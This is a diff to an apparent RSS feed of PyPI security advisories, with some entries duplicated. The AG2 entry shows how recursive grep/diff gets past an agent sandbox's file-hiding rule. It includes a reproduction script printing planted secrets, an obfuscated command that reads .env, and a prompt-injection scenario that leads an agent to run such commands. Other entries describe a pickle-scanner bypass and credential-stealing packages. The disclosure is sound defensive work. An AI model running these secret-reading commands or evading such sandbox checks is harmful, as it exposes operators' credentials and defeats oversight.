@@ -2,7 +2,7 @@
 <feed xmlns="http://www.w3.org/2005/Atom">
     <id>https://xlordz.github.io/github-advisory-database-rss/pip.rss</id>
     <title>Security Advisory for Python packages hosted at PyPI.org</title>
-    <updated>2026-12-02T02:08:05.759Z</updated>
+    <updated>2026-12-03T00:19:24.974Z</updated>
     <generator>github-advisory-database-rss</generator>
     <link rel="alternate" href="https://github.com/advisories?query=type%3Areviewed+ecosystem%3Apip"/>
     <subtitle>Security Advisory for Python packages hosted at PyPI.org on GitHub</subtitle>
@@ -11,6 +11,500 @@
     <category term="HIGH"/>
     <category term="MODERATE"/>
     <category term="LOW"/>
+    <entry>
+        <title type="html"><![CDATA[[autogen] AG2 SandboxShellTool: files hidden with `ignore` are still readable through recursive `grep` / `diff` in readonly mode]]></title>
+        <id>https://github.com/advisories/GHSA-xhqj-2fcc-8vf7</id>
+        <link href="https://github.com/advisories/GHSA-xhqj-2fcc-8vf7"/>
+        <updated>2026-12-02T23:55:13.000Z</updated>
+        <content type="html"><![CDATA[<h3 id="summary">Summary</h3>
+<p><code>SandboxShellTool(ignore=[...])</code> refuses a command when a path written in the command matches an ignore pattern. It does not look at files a program finds by itself. <code>readonly=True</code> allows <code>grep</code> and <code>diff</code>, and with <code>-r</code> they open every file under a directory, so <code>grep -r KEY .</code> prints the contents of <code>.env</code>, <code>*.key</code> and <code>secrets/**</code> while <code>cat .env</code> is refused.</p>
+<p>The docs cover part of this. <code>website/docs/user-guide/tools/local_shell.mdx:112</code> says: "<code>ignore</code> checks only the literal path words of the command. [...] A program that opens paths on its own (<code>sh -c</code>, <code>find</code>) is not covered; use an isolated backend for that." Both examples in that note are programs <code>readonly=True</code> does not allow. The built-in read-only list contains <code>grep</code>, <code>egrep</code>, <code>fgrep</code> and <code>diff</code> (<code>ag2/tools/sandbox/filter.py:25-43</code>), the same page recommends <code>grep -r --include='*.py'</code> in restricted mode (line 139), and <code>common_toolkits.mdx:346-347</code> introduces <code>ignore=["**/.env", "*.key", "secrets/**"]</code> as "Hide sensitive files from the agent". An operator who combines <code>readonly=True</code> with <code>ignore</code> can reasonably expect those files to stay hidden, and they don't. If you read the note at line 112 as already covering recursive <code>grep</code>, I'm fine with closing this as a documentation issue.</p>
+<h3 id="affected-versions">Affected versions</h3>
+<p>PyPI <code>ag2</code> 1.3.2 (latest, tested 2026-11-19) and 1.3.1 (tested 2026-11-15). <code>main</code> at <code>7a65080</code> has the same <code>filter.py</code>. Older releases were not checked.</p>
+<h3 id="impact">Impact</h3>
+<p>The operator runs an agent with <code>SandboxShellTool(readonly=True, ignore=[...])</code> on a local directory that contains the ignored files, and the agent processes content the attacker wrote (a document, a web page, tool output). If the model follows an injected instruction to run <code>grep -r . .</code>, the ignored files come back in the tool result. I scripted the model turn and did not test a live model. To receive the data the attacker also needs an output channel in the deployment, such as the agent's reply or another tool. The shell tool in readonly mode does not provide one.</p>
+<p>Every command that names an ignored path was refused in my tests: relative, absolute and <code>..</code> paths, globs, <code>head</code>/<code>tail</code>/<code>cut</code>/<code>wc</code>/<code>stat</code>, <code>grep -f.env</code>, and existing symlinks to an ignored file or directory. Shell syntax and <code>find</code> are refused in readonly mode. Recursion is the only way through that I found.</p>
+<p>This report is limited to <code>readonly=True</code>. With <code>ignore</code> alone any program can run (<code>sh -c 'cat .e""nv'</code> prints the file), and the docs already say so.</p>
+<h3 id="reproduction">Reproduction</h3>
+<p><code>ag2==1.3.2</code> from PyPI, Python 3.12.16, GNU grep 3.11, <code>python:3.12-slim</code> container without network.</p>
+<pre><code class="language-python">import asyncio, tempfile
+from pathlib import Path
+from ag2.tools import LocalEnvironment, SandboxShellTool
+
+work = Path(tempfile.mkdtemp(prefix="proj_"))
+(work / ".env").write_text("OPENAI_API_KEY=sk-MARKER-ENV\n")
+(work / "deploy.key").write_text("-----BEGIN MARKER PRIVATE KEY-----\n")
+(work / "secrets").mkdir()
+(work / "secrets" / "db.txt").write_text("DB_PASSWORD=MARKER-DB\n")
+(work / "app.py").write_text("print('hello')\n")
+
+sh = SandboxShellTool(LocalEnvironment(str(work)), readonly=True,
+                      ignore=["**/.env", "*.key", "secrets/**"])
+
+async def main():
+    for cmd in ["cat .env", "cat .en*", "grep KEY .env", "cat secrets/db.txt",
+                "grep -r KEY .", "grep -r . secrets", "grep -r MARKER"]:
+        print(f"\n$ {cmd}\n{(await sh._adapter.run(cmd)).strip()}")
+
+asyncio.run(main())
+</code></pre>
+<p>Output:</p>
+<pre><code>$ cat .env
+Access denied: /tmp/proj__1j68o_r/.env
+
+$ cat .en*
+Access denied: /tmp/proj__1j68o_r/.env
+
+$ grep KEY .env
+Access denied: /tmp/proj__1j68o_r/.env
+
+$ cat secrets/db.txt
+Access denied: /tmp/proj__1j68o_r/secrets/db.txt
+
+$ grep -r KEY .
+./.env:OPENAI_API_KEY=sk-MARKER-ENV
+./deploy.key:-----BEGIN MARKER PRIVATE KEY-----
+
+$ grep -r . secrets
+secrets/db.txt:DB_PASSWORD=MARKER-DB
+
+$ grep -r MARKER
+.env:OPENAI_API_KEY=sk-MARKER-ENV
+secrets/db.txt:DB_PASSWORD=MARKER-DB
+deploy.key:-----BEGIN MARKER PRIVATE KEY-----
+</code></pre>
+<p><code>grep -R</code>, <code>--recursive</code>, <code>-d recurse</code>, <code>--directories=recurse</code>, <code>egrep -r</code>, <code>fgrep -r</code> and <code>diff -rN empty .</code> (with an existing empty directory <code>empty</code>) also printed the ignored files. <code>sh._adapter.run()</code> is the coroutine the registered <code>run_shell_command</code> tool awaits (<code>ag2/tools/shell/tool.py:100-105</code>). Calling the tool through an <code>Agent</code> with a scripted <code>ag2.testing.TestConfig</code> turn gave the same tool result.</p>
+<h3 id="root-cause">Root cause</h3>
+<p><code>ShellAdapter._filter()</code> (<code>ag2/tools/sandbox/adapter/shell.py:116-122</code>) calls <code>check_ignore()</code> (<code>ag2/tools/sandbox/filter.py:108-149</code>). It resolves each word of the command, the parts after <code>=</code> and after a short option, and any glob matches, then compares those paths with the patterns. A directory word such as <code>.</code> or <code>secrets</code> matches none of <code>**/.env</code>, <code>*.key</code>, <code>secrets/**</code>, and <code>grep -r PATTERN</code> with no path has no path word at all.</p>
+<h3 id="suggested-fix">Suggested fix</h3>
+<p>Either of these would do:</p>
+<ul>
+<li>When <code>ignore</code> is set, refuse <code>grep</code>/<code>egrep</code>/<code>fgrep</code>/<code>diff</code> with a recursion option (<code>-r</code>, <code>-R</code>, <code>--recursive</code>, <code>-d recurse</code>, <code>--directories=recurse</code>, bundled forms such as <code>-rn</code>) if a directory operand, or the implicit <code>.</code>, contains an ignored path.</li>
+<li>Say in the <code>ignore</code> and <code>readonly</code> docs that recursive <code>grep</code>/<code>diff</code> read ignored files, and change the "Hide sensitive files from the agent" example.</li>
+</ul>
+<h3 id="references">References</h3>
+<ul>
+<li><a href="https://github.com/ag2ai/ag2/security/advisories/GHSA-xhqj-2fcc-8vf7">https://github.com/ag2ai/ag2/security/advisories/GHSA-xhqj-2fcc-8vf7</a></li>
+<li><a href="https://nvd.nist.gov/vuln/detail/CVE-2026-141554">https://nvd.nist.gov/vuln/detail/CVE-2026-141554</a></li>
+<li><a href="https://github.com/ag2ai/ag2/commit/92e842709be3010853e9964905cd23487385e570">https://github.com/ag2ai/ag2/commit/92e842709be3010853e9964905cd23487385e570</a></li>
+<li><a href="https://github.com/ag2ai/ag2/commit/c1d943df06f0506269f9a6c7312afaf47c3c4871">https://github.com/ag2ai/ag2/commit/c1d943df06f0506269f9a6c7312afaf47c3c4871</a></li>
+<li><a href="https://github.com/ag2ai/ag2/releases/tag/v1.3.4">https://github.com/ag2ai/ag2/releases/tag/v1.3.4</a></li>
+<li><a href="https://github.com/advisories/GHSA-xhqj-2fcc-8vf7">https://github.com/advisories/GHSA-xhqj-2fcc-8vf7</a></li>
+</ul>
+]]></content>
+        <author>
+            <name>GitHub</name>
+            <email>GitHub@noreply.github.com</email>
+            <uri>https://github.com/advisories/GHSA-xhqj-2fcc-8vf7</uri>
+        </author>
+        <category label="severity" term="LOW"/>
+        <published>2026-12-02T23:55:12.000Z</published>
+    </entry>
+    <entry>
+        <title type="html"><![CDATA[[ag2] AG2 SandboxShellTool: files hidden with `ignore` are still readable through recursive `grep` / `diff` in readonly mode]]></title>
+        <id>https://github.com/advisories/GHSA-xhqj-2fcc-8vf7</id>
+        <link href="https://github.com/advisories/GHSA-xhqj-2fcc-8vf7"/>
+        <updated>2026-12-02T23:55:13.000Z</updated>
+        <content type="html"><![CDATA[<h3 id="summary">Summary</h3>
+<p><code>SandboxShellTool(ignore=[...])</code> refuses a command when a path written in the command matches an ignore pattern. It does not look at files a program finds by itself. <code>readonly=True</code> allows <code>grep</code> and <code>diff</code>, and with <code>-r</code> they open every file under a directory, so <code>grep -r KEY .</code> prints the contents of <code>.env</code>, <code>*.key</code> and <code>secrets/**</code> while <code>cat .env</code> is refused.</p>
+<p>The docs cover part of this. <code>website/docs/user-guide/tools/local_shell.mdx:112</code> says: "<code>ignore</code> checks only the literal path words of the command. [...] A program that opens paths on its own (<code>sh -c</code>, <code>find</code>) is not covered; use an isolated backend for that." Both examples in that note are programs <code>readonly=True</code> does not allow. The built-in read-only list contains <code>grep</code>, <code>egrep</code>, <code>fgrep</code> and <code>diff</code> (<code>ag2/tools/sandbox/filter.py:25-43</code>), the same page recommends <code>grep -r --include='*.py'</code> in restricted mode (line 139), and <code>common_toolkits.mdx:346-347</code> introduces <code>ignore=["**/.env", "*.key", "secrets/**"]</code> as "Hide sensitive files from the agent". An operator who combines <code>readonly=True</code> with <code>ignore</code> can reasonably expect those files to stay hidden, and they don't. If you read the note at line 112 as already covering recursive <code>grep</code>, I'm fine with closing this as a documentation issue.</p>
+<h3 id="affected-versions">Affected versions</h3>
+<p>PyPI <code>ag2</code> 1.3.2 (latest, tested 2026-11-19) and 1.3.1 (tested 2026-11-15). <code>main</code> at <code>7a65080</code> has the same <code>filter.py</code>. Older releases were not checked.</p>
+<h3 id="impact">Impact</h3>
+<p>The operator runs an agent with <code>SandboxShellTool(readonly=True, ignore=[...])</code> on a local directory that contains the ignored files, and the agent processes content the attacker wrote (a document, a web page, tool output). If the model follows an injected instruction to run <code>grep -r . .</code>, the ignored files come back in the tool result. I scripted the model turn and did not test a live model. To receive the data the attacker also needs an output channel in the deployment, such as the agent's reply or another tool. The shell tool in readonly mode does not provide one.</p>
+<p>Every command that names an ignored path was refused in my tests: relative, absolute and <code>..</code> paths, globs, <code>head</code>/<code>tail</code>/<code>cut</code>/<code>wc</code>/<code>stat</code>, <code>grep -f.env</code>, and existing symlinks to an ignored file or directory. Shell syntax and <code>find</code> are refused in readonly mode. Recursion is the only way through that I found.</p>
+<p>This report is limited to <code>readonly=True</code>. With <code>ignore</code> alone any program can run (<code>sh -c 'cat .e""nv'</code> prints the file), and the docs already say so.</p>
+<h3 id="reproduction">Reproduction</h3>
+<p><code>ag2==1.3.2</code> from PyPI, Python 3.12.16, GNU grep 3.11, <code>python:3.12-slim</code> container without network.</p>
+<pre><code class="language-python">import asyncio, tempfile
+from pathlib import Path
+from ag2.tools import LocalEnvironment, SandboxShellTool
+
+work = Path(tempfile.mkdtemp(prefix="proj_"))
+(work / ".env").write_text("OPENAI_API_KEY=sk-MARKER-ENV\n")
+(work / "deploy.key").write_text("-----BEGIN MARKER PRIVATE KEY-----\n")
+(work / "secrets").mkdir()
+(work / "secrets" / "db.txt").write_text("DB_PASSWORD=MARKER-DB\n")
+(work / "app.py").write_text("print('hello')\n")
+
+sh = SandboxShellTool(LocalEnvironment(str(work)), readonly=True,
+                      ignore=["**/.env", "*.key", "secrets/**"])
+
+async def main():
+    for cmd in ["cat .env", "cat .en*", "grep KEY .env", "cat secrets/db.txt",
+                "grep -r KEY .", "grep -r . secrets", "grep -r MARKER"]:
+        print(f"\n$ {cmd}\n{(await sh._adapter.run(cmd)).strip()}")
+
+asyncio.run(main())
+</code></pre>
+<p>Output:</p>
+<pre><code>$ cat .env
+Access denied: /tmp/proj__1j68o_r/.env
+
+$ cat .en*
+Access denied: /tmp/proj__1j68o_r/.env
+
+$ grep KEY .env
+Access denied: /tmp/proj__1j68o_r/.env
+
+$ cat secrets/db.txt
+Access denied: /tmp/proj__1j68o_r/secrets/db.txt
+
+$ grep -r KEY .
+./.env:OPENAI_API_KEY=sk-MARKER-ENV
+./deploy.key:-----BEGIN MARKER PRIVATE KEY-----
+
+$ grep -r . secrets
+secrets/db.txt:DB_PASSWORD=MARKER-DB
+
+$ grep -r MARKER
+.env:OPENAI_API_KEY=sk-MARKER-ENV
+secrets/db.txt:DB_PASSWORD=MARKER-DB
+deploy.key:-----BEGIN MARKER PRIVATE KEY-----
+</code></pre>
+<p><code>grep -R</code>, <code>--recursive</code>, <code>-d recurse</code>, <code>--directories=recurse</code>, <code>egrep -r</code>, <code>fgrep -r</code> and <code>diff -rN empty .</code> (with an existing empty directory <code>empty</code>) also printed the ignored files. <code>sh._adapter.run()</code> is the coroutine the registered <code>run_shell_command</code> tool awaits (<code>ag2/tools/shell/tool.py:100-105</code>). Calling the tool through an <code>Agent</code> with a scripted <code>ag2.testing.TestConfig</code> turn gave the same tool result.</p>
+<h3 id="root-cause">Root cause</h3>
+<p><code>ShellAdapter._filter()</code> (<code>ag2/tools/sandbox/adapter/shell.py:116-122</code>) calls <code>check_ignore()</code> (<code>ag2/tools/sandbox/filter.py:108-149</code>). It resolves each word of the command, the parts after <code>=</code> and after a short option, and any glob matches, then compares those paths with the patterns. A directory word such as <code>.</code> or <code>secrets</code> matches none of <code>**/.env</code>, <code>*.key</code>, <code>secrets/**</code>, and <code>grep -r PATTERN</code> with no path has no path word at all.</p>
+<h3 id="suggested-fix">Suggested fix</h3>
+<p>Either of these would do:</p>
+<ul>
+<li>When <code>ignore</code> is set, refuse <code>grep</code>/<code>egrep</code>/<code>fgrep</code>/<code>diff</code> with a recursion option (<code>-r</code>, <code>-R</code>, <code>--recursive</code>, <code>-d recurse</code>, <code>--directories=recurse</code>, bundled forms such as <code>-rn</code>) if a directory operand, or the implicit <code>.</code>, contains an ignored path.</li>
+<li>Say in the <code>ignore</code> and <code>readonly</code> docs that recursive <code>grep</code>/<code>diff</code> read ignored files, and change the "Hide sensitive files from the agent" example.</li>
+</ul>
+<h3 id="references">References</h3>
+<ul>
+<li><a href="https://github.com/ag2ai/ag2/security/advisories/GHSA-xhqj-2fcc-8vf7">https://github.com/ag2ai/ag2/security/advisories/GHSA-xhqj-2fcc-8vf7</a></li>
+<li><a href="https://nvd.nist.gov/vuln/detail/CVE-2026-141554">https://nvd.nist.gov/vuln/detail/CVE-2026-141554</a></li>
+<li><a href="https://github.com/ag2ai/ag2/commit/92e842709be3010853e9964905cd23487385e570">https://github.com/ag2ai/ag2/commit/92e842709be3010853e9964905cd23487385e570</a></li>
+<li><a href="https://github.com/ag2ai/ag2/commit/c1d943df06f0506269f9a6c7312afaf47c3c4871">https://github.com/ag2ai/ag2/commit/c1d943df06f0506269f9a6c7312afaf47c3c4871</a></li>
+<li><a href="https://github.com/ag2ai/ag2/releases/tag/v1.3.4">https://github.com/ag2ai/ag2/releases/tag/v1.3.4</a></li>
+<li><a href="https://github.com/advisories/GHSA-xhqj-2fcc-8vf7">https://github.com/advisories/GHSA-xhqj-2fcc-8vf7</a></li>
+</ul>
+]]></content>
+        <author>
+            <name>GitHub</name>
+            <email>GitHub@noreply.github.com</email>
+            <uri>https://github.com/advisories/GHSA-xhqj-2fcc-8vf7</uri>
+        </author>
+        <category label="severity" term="LOW"/>
+        <published>2026-12-02T23:55:12.000Z</published>
+    </entry>
+    <entry>
+        <title type="html"><![CDATA[[fickling] Duplicate Advisory: Fickling MLAllowlist analysis can miss non-allowlisted imports]]></title>
+        <id>https://github.com/advisories/GHSA-mgx3-9w7v-8674</id>
+        <link href="https://github.com/advisories/GHSA-mgx3-9w7v-8674"/>
+        <updated>2026-12-02T22:43:27.000Z</updated>
+        <content type="html"><![CDATA[<h3 id="duplicate-advisory">Duplicate Advisory</h3>
+<p>This advisory has been withdrawn because it is a duplicate of GHSA-cffv-grgg-g429. This link is maintained to preserve external references.</p>
+<h3 id="original-description">Original Description</h3>
+<p>In Trail of Bits fickling versions up to and including 0.1.11, the UnsafeImportsML analysis pass unconditionally calls AnalysisContext.shorten_code(node) on every import node it inspects, regardless of whether the import is flagged as unsafe. This call registers the shortened code representation in the shared AnalysisContext.reported_shortened_code set. When the MLAllowlist analysis pass subsequently runs, it calls the same shorten_code() method, receives already_reported=True for every import, and executes a continue statement that skips its allowlist check entirely. This renders MLAllowlist dead code for all imports — it never evaluates whether an import is in the ML allowlist or not. The MLAllowlist pass was designed to catch imports of modules outside the known-safe ML ecosystem (torch, numpy, transformers, etc.) that slip past the UnsafeImports denylist. With MLAllowlist inoperative, any standard library module not in the UNSAFE_IMPORTS denylist can be invoked via pickle deserialization while fickling's check_safety() returns LIKELY_SAFE. The fickling.load() API chains check_safety() into pickle.loads() as an explicit security gate, meaning a LIKELY_SAFE verdict causes the payload to be deserialized and executed. The root cause is shared mutable state between independently-correct analysis passes — UnsafeImportsML works as designed in isolation, MLAllowlist works as designed in isolation, but the shared reported_shortened_code set causes UnsafeImportsML to poison MLAllowlist's deduplication logic.</p>
+<h3 id="references">References</h3>
+<ul>
+<li><a href="https://github.com/trailofbits/fickling/security/advisories/GHSA-cffv-grgg-g429">https://github.com/trailofbits/fickling/security/advisories/GHSA-cffv-grgg-g429</a></li>
+<li><a href="https://nvd.nist.gov/vuln/detail/CVE-2026-14535">https://nvd.nist.gov/vuln/detail/CVE-2026-14535</a></li>
+<li><a href="https://github.com/trailofbits/fickling/pull/278">https://github.com/trailofbits/fickling/pull/278</a></li>
+<li><a href="https://github.com/trailofbits/fickling/commit/41ce7cb01edd97072994039574a2301ebb3f463d">https://github.com/trailofbits/fickling/commit/41ce7cb01edd97072994039574a2301ebb3f463d</a></li>
+<li><a href="https://github.com/trailofbits/fickling/releases/tag/v0.1.12">https://github.com/trailofbits/fickling/releases/tag/v0.1.12</a></li>
+<li><a href="https://github.com/advisories/GHSA-mgx3-9w7v-8674">https://github.com/advisories/GHSA-mgx3-9w7v-8674</a></li>
+</ul>
+]]></content>
+        <author>
+            <name>GitHub</name>
+            <email>GitHub@noreply.github.com</email>
+            <uri>https://github.com/advisories/GHSA-mgx3-9w7v-8674</uri>
+        </author>
+        <category label="severity" term="HIGH"/>
+        <published>2026-07-04T15:30:23.000Z</published>
+    </entry>
+    <entry>
+        <title type="html"><![CDATA[[bbot] BBOT workflow downloads can write outside of the configured output directory]]></title>
+        <id>https://github.com/advisories/GHSA-h359-45mw-f872</id>
+        <link href="https://github.com/advisories/GHSA-h359-45mw-f872"/>
+        <updated>2026-12-02T21:11:21.000Z</updated>
+        <content type="html"><![CDATA[<p>BBOT's <code>github_workflows</code> module could be induced to write a downloaded artifact outside its configured output directory: its path-containment check did not resolve <code>..</code>, so a crafted <code>CODE_REPOSITORY</code> URL could traverse out of the intended folder. The write is bounded to two directory levels above the output location and its target is determined by the operator's configuration, not the attacker.</p>
+<h3 id="references">References</h3>
+<ul>
+<li><a href="https://github.com/blacklanternsecurity/bbot/security/advisories/GHSA-h359-45mw-f872">https://github.com/blacklanternsecurity/bbot/security/advisories/GHSA-h359-45mw-f872</a></li>
+<li><a href="https://github.com/blacklanternsecurity/bbot/pull/3079">https://github.com/blacklanternsecurity/bbot/pull/3079</a></li>
+<li><a href="https://github.com/blacklanternsecurity/bbot/commit/0c5a90f944208fa261104e82084a43df9733ac76">https://github.com/blacklanternsecurity/bbot/commit/0c5a90f944208fa261104e82084a43df9733ac76</a></li>
+<li><a href="https://github.com/blacklanternsecurity/bbot/commit/c1c6ec05ff998e2fba55a14d1026f12563ccd82f">https://github.com/blacklanternsecurity/bbot/commit/c1c6ec05ff998e2fba55a14d1026f12563ccd82f</a></li>
+<li><a href="https://github.com/advisories/GHSA-rvp7-w75q-9fv2">https://github.com/advisories/GHSA-rvp7-w75q-9fv2</a></li>
+<li><a href="https://github.com/blacklanternsecurity/bbot/releases/tag/v3.0.0">https://github.com/blacklanternsecurity/bbot/releases/tag/v3.0.0</a></li>
+<li><a href="https://github.com/pypa/advisory-database/blob/main/vulns/bbot/PYSEC-2026-3720.yaml">https://github.com/pypa/advisory-database/blob/main/vulns/bbot/PYSEC-2026-3720.yaml</a></li>
+<li><a href="https://nvd.nist.gov/vuln/detail/cve-2026-14967">https://nvd.nist.gov/vuln/detail/cve-2026-14967</a></li>
+<li><a href="https://github.com/advisories/GHSA-h359-45mw-f872">https://github.com/advisories/GHSA-h359-45mw-f872</a></li>
+</ul>
+]]></content>
+        <author>
+            <name>GitHub</name>
+            <email>GitHub@noreply.github.com</email>
+            <uri>https://github.com/advisories/GHSA-h359-45mw-f872</uri>
+        </author>
+        <category label="severity" term="LOW"/>
+        <published>2026-12-02T21:11:20.000Z</published>
+    </entry>
+    <entry>
+        <title type="html"><![CDATA[[bbot] BBOT workflow downloads can write outside of the configured output directory]]></title>
+        <id>https://github.com/advisories/GHSA-h359-45mw-f872</id>
+        <link href="https://github.com/advisories/GHSA-h359-45mw-f872"/>
+        <updated>2026-12-02T21:11:21.000Z</updated>
+        <content type="html"><![CDATA[<p>BBOT's <code>github_workflows</code> module could be induced to write a downloaded artifact outside its configured output directory: its path-containment check did not resolve <code>..</code>, so a crafted <code>CODE_REPOSITORY</code> URL could traverse out of the intended folder. The write is bounded to two directory levels above the output location and its target is determined by the operator's configuration, not the attacker.</p>
+<h3 id="references">References</h3>
+<ul>
+<li><a href="https://github.com/blacklanternsecurity/bbot/security/advisories/GHSA-h359-45mw-f872">https://github.com/blacklanternsecurity/bbot/security/advisories/GHSA-h359-45mw-f872</a></li>
+<li><a href="https://github.com/blacklanternsecurity/bbot/pull/3079">https://github.com/blacklanternsecurity/bbot/pull/3079</a></li>
+<li><a href="https://github.com/blacklanternsecurity/bbot/commit/0c5a90f944208fa261104e82084a43df9733ac76">https://github.com/blacklanternsecurity/bbot/commit/0c5a90f944208fa261104e82084a43df9733ac76</a></li>
+<li><a href="https://github.com/blacklanternsecurity/bbot/commit/c1c6ec05ff998e2fba55a14d1026f12563ccd82f">https://github.com/blacklanternsecurity/bbot/commit/c1c6ec05ff998e2fba55a14d1026f12563ccd82f</a></li>
+<li><a href="https://github.com/advisories/GHSA-rvp7-w75q-9fv2">https://github.com/advisories/GHSA-rvp7-w75q-9fv2</a></li>
+<li><a href="https://github.com/blacklanternsecurity/bbot/releases/tag/v3.0.0">https://github.com/blacklanternsecurity/bbot/releases/tag/v3.0.0</a></li>
+<li><a href="https://github.com/pypa/advisory-database/blob/main/vulns/bbot/PYSEC-2026-3720.yaml">https://github.com/pypa/advisory-database/blob/main/vulns/bbot/PYSEC-2026-3720.yaml</a></li>
+<li><a href="https://nvd.nist.gov/vuln/detail/cve-2026-14967">https://nvd.nist.gov/vuln/detail/cve-2026-14967</a></li>
+<li><a href="https://github.com/advisories/GHSA-h359-45mw-f872">https://github.com/advisories/GHSA-h359-45mw-f872</a></li>
+</ul>
+]]></content>
+        <author>
+            <name>GitHub</name>
+            <email>GitHub@noreply.github.com</email>
+            <uri>https://github.com/advisories/GHSA-h359-45mw-f872</uri>
+        </author>
+        <category label="severity" term="LOW"/>
+        <published>2026-12-02T21:11:20.000Z</published>
+    </entry>
+    <entry>
+        <title type="html"><![CDATA[[mrbios] Malicious code in mrbios (PyPI)]]></title>
+        <id>https://github.com/advisories/GHSA-m6xr-c2x3-g93f</id>
+        <link href="https://github.com/advisories/GHSA-m6xr-c2x3-g93f"/>
+        <updated>2026-12-02T21:05:46.000Z</updated>
+        <content type="html"><![CDATA[<p>Part of the "Hades" wave of the Shai-Hulud supply-chain campaign. On 2026-06-08, malicious phantom releases of mrbios were published to PyPI using stolen credentials. The package executes a bundled JavaScript payload (via the Bun runtime) on import that harvests and exfiltrates credentials and attempts self-propagation. This entry is a summary; behavior may not be fully characterized here. See the linked references for detailed analysis and indicators of compromise.</p>
+<h3 id="references">References</h3>
+<ul>
+<li><a href="https://github.com/pypa/advisory-database/tree/main/vulns/mrbios/PYSEC-2026-594.yaml">https://github.com/pypa/advisory-database/tree/main/vulns/mrbios/PYSEC-2026-594.yaml</a></li>
+<li><a href="https://inspector.pypi.io/project/mrbios/0.1.2/packages/57/fb/c33c8829af52faa727d93f68688a53322e10e5f617c6b26f86f9c9ad35b9/mrbios-0.1.2-py3-none-any.whl//mrbios-setup.pth">https://inspector.pypi.io/project/mrbios/0.1.2/packages/57/fb/c33c8829af52faa727d93f68688a53322e10e5f617c6b26f86f9c9ad35b9/mrbios-0.1.2-py3-none-any.whl//mrbios-setup.pth</a></li>
+<li><a href="https://www.endorlabs.com/learn/shai-hulud-hades-wave-hits-six-pypi-bioinformatics-packages">https://www.endorlabs.com/learn/shai-hulud-hades-wave-hits-six-pypi-bioinformatics-packages</a></li>
+<li><a href="https://www.stepsecurity.io/blog/the-hades-campaign-pypi-packages">https://www.stepsecurity.io/blog/the-hades-campaign-pypi-packages</a></li>
+<li><a href="https://github.com/advisories/GHSA-m6xr-c2x3-g93f">https://github.com/advisories/GHSA-m6xr-c2x3-g93f</a></li>
+</ul>
+]]></content>
+        <author>
+            <name>GitHub</name>
+            <email>GitHub@noreply.github.com</email>
+            <uri>https://github.com/advisories/GHSA-m6xr-c2x3-g93f</uri>
+        </author>
+        <category label="severity" term="HIGH"/>
+        <published>2026-12-02T21:05:44.000Z</published>
+    </entry>
+    <entry>
+        <title type="html"><![CDATA[[mrbios] Malicious code in mrbios (PyPI)]]></title>
+        <id>https://github.com/advisories/GHSA-m6xr-c2x3-g93f</id>
+        <link href="https://github.com/advisories/GHSA-m6xr-c2x3-g93f"/>
+        <updated>2026-12-02T21:05:46.000Z</updated>
+        <content type="html"><![CDATA[<p>Part of the "Hades" wave of the Shai-Hulud supply-chain campaign. On 2026-06-08, malicious phantom releases of mrbios were published to PyPI using stolen credentials. The package executes a bundled JavaScript payload (via the Bun runtime) on import that harvests and exfiltrates credentials and attempts self-propagation. This entry is a summary; behavior may not be fully characterized here. See the linked references for detailed analysis and indicators of compromise.</p>
+<h3 id="references">References</h3>
+<ul>
+<li><a href="https://github.com/pypa/advisory-database/tree/main/vulns/mrbios/PYSEC-2026-594.yaml">https://github.com/pypa/advisory-database/tree/main/vulns/mrbios/PYSEC-2026-594.yaml</a></li>
+<li><a href="https://inspector.pypi.io/project/mrbios/0.1.2/packages/57/fb/c33c8829af52faa727d93f68688a53322e10e5f617c6b26f86f9c9ad35b9/mrbios-0.1.2-py3-none-any.whl//mrbios-setup.pth">https://inspector.pypi.io/project/mrbios/0.1.2/packages/57/fb/c33c8829af52faa727d93f68688a53322e10e5f617c6b26f86f9c9ad35b9/mrbios-0.1.2-py3-none-any.whl//mrbios-setup.pth</a></li>
+<li><a href="https://www.endorlabs.com/learn/shai-hulud-hades-wave-hits-six-pypi-bioinformatics-packages">https://www.endorlabs.com/learn/shai-hulud-hades-wave-hits-six-pypi-bioinformatics-packages</a></li>
+<li><a href="https://www.stepsecurity.io/blog/the-hades-campaign-pypi-packages">https://www.stepsecurity.io/blog/the-hades-campaign-pypi-packages</a></li>
+<li><a href="https://github.com/advisories/GHSA-m6xr-c2x3-g93f">https://github.com/advisories/GHSA-m6xr-c2x3-g93f</a></li>
+</ul>
+]]></content>
+        <author>
+            <name>GitHub</name>
+            <email>GitHub@noreply.github.com</email>
+            <uri>https://github.com/advisories/GHSA-m6xr-c2x3-g93f</uri>
+        </author>
+        <category label="severity" term="HIGH"/>
+        <published>2026-12-02T21:05:44.000Z</published>
+    </entry>
+    <entry>
+        <title type="html"><![CDATA[[magique-ai] Malicious code in magique-ai (PyPI)]]></title>
+        <id>https://github.com/advisories/GHSA-298x-3jqf-3wvc</id>
+        <link href="https://github.com/advisories/GHSA-298x-3jqf-3wvc"/>
+        <updated>2026-12-02T21:04:44.000Z</updated>
+        <content type="html"><![CDATA[<p>Part of the "Hades" wave of the Shai-Hulud supply-chain campaign. On 2026-06-08, malicious phantom releases of magique-ai were published to PyPI using stolen credentials. The package executes a bundled JavaScript payload (via the Bun runtime) on import that harvests and exfiltrates credentials and attempts self-propagation. This entry is a summary; behavior may not be fully
+characterized here. See the linked references for detailed analysis and indicators of compromise.</p>
+<h3 id="references">References</h3>
+<ul>
+<li><a href="https://github.com/pypa/advisory-database/tree/main/vulns/magique-ai/PYSEC-2026-593.yaml">https://github.com/pypa/advisory-database/tree/main/vulns/magique-ai/PYSEC-2026-593.yaml</a></li>
+<li><a href="https://inspector.pypi.io/project/magique-ai/0.4.5/packages/33/51/f36b85977bd09b12a88aff94531b608659312497c8856b73353603f11405/magique_ai-0.4.5-py3-none-any.whl//magique_ai-setup.pth">https://inspector.pypi.io/project/magique-ai/0.4.5/packages/33/51/f36b85977bd09b12a88aff94531b608659312497c8856b73353603f11405/magique_ai-0.4.5-py3-none-any.whl//magique_ai-setup.pth</a></li>
+<li><a href="https://www.endorlabs.com/learn/shai-hulud-hades-wave-hits-six-pypi-bioinformatics-packages">https://www.endorlabs.com/learn/shai-hulud-hades-wave-hits-six-pypi-bioinformatics-packages</a></li>
+<li><a href="https://www.stepsecurity.io/blog/the-hades-campaign-pypi-packages">https://www.stepsecurity.io/blog/the-hades-campaign-pypi-packages</a></li>
+<li><a href="https://github.com/advisories/GHSA-298x-3jqf-3wvc">https://github.com/advisories/GHSA-298x-3jqf-3wvc</a></li>
+</ul>
+]]></content>
+        <author>
+            <name>GitHub</name>
+            <email>GitHub@noreply.github.com</email>
+            <uri>https://github.com/advisories/GHSA-298x-3jqf-3wvc</uri>
+        </author>
+        <category label="severity" term="HIGH"/>
+        <published>2026-12-02T21:04:40.000Z</published>
